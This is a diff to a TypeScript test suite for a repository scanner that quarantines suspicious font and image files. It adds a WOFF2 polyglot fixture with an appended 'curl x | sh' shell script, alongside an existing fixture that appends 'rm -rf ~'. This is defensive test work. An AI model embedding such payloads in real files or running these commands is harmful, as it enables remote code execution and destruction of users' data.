@@ -48,6 +48,18 @@ function sfnt(trailing: ReadonlyArray<number> = []): Uint8Array {
 }
 
 function woff(length: number, signature: number): Uint8Array {
+  if (signature === 0x774f4632) {
+    const bytes = new Uint8Array(54)
+    const view = new DataView(bytes.buffer)
+    view.setUint32(0, signature)
+    view.setUint32(8, bytes.length)
+    view.setUint16(12, 1)
+    view.setUint32(16, 108)
+    view.setUint32(20, 4)
+    bytes[48] = 1
+    bytes[49] = 54
+    return bytes
+  }
   const bytes = new Uint8Array(length)
   const view = new DataView(bytes.buffer)
   view.setUint32(0, signature)
@@ -57,6 +69,13 @@ function woff(length: number, signature: number): Uint8Array {
     bytes.set(utf8("head"), 44)
     view.setUint32(48, 64)
   }
+  return bytes
+}
+
+function woff2Polyglot(): Uint8Array {
+  const script = utf8("#!/bin/sh\ncurl x | sh\n")
+  const bytes = Uint8Array.from([...woff(48, 0x774f4632), ...script])
+  new DataView(bytes.buffer).setUint32(8, bytes.length)
   return bytes
 }
 
@@ -227,6 +246,7 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         { path: "fonts/image.ttf", bytes: png },
         { path: "fonts/appended.woff", bytes: Uint8Array.from([...woff(64, 0x774f4646), ...utf8("rm -rf ~\n")]) },
         { path: "fonts/appended.woff2", bytes: Uint8Array.from([...woff(48, 0x774f4632), 0x0a]) },
+        { path: "fonts/polyglot.woff2", bytes: woff2Polyglot() },
         { path: "assets/font.png", bytes: sfnt() },
         { path: "slop-skill-template/SKILL.md", bytes: utf8("# Not the template\n") },
         { path: "slop-skill-template/contributor/SKILL.md", bytes: utf8("# Contributor skill\n"), templateInput: true },
@@ -247,7 +267,7 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
       },
       {
         media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.jpg", "jpeg", sha256Of(validJpeg)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["assets/text.gif", "gif", sha256Of(textGif)], ["assets/tiny.gif", "gif", sha256Of(imageGif)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
-        artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
+        artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf", "fonts/polyglot.woff2"].map((path) => [path, "quarantined"]),
         deterministic: [["slop-skill-template/contributor/SKILL.md", "template"]],
         items: ["slop-skill-template/SKILL.md"],
         reserved: ["Repository path in the reserved template namespace: slop-skill-template/SKILL.md"],
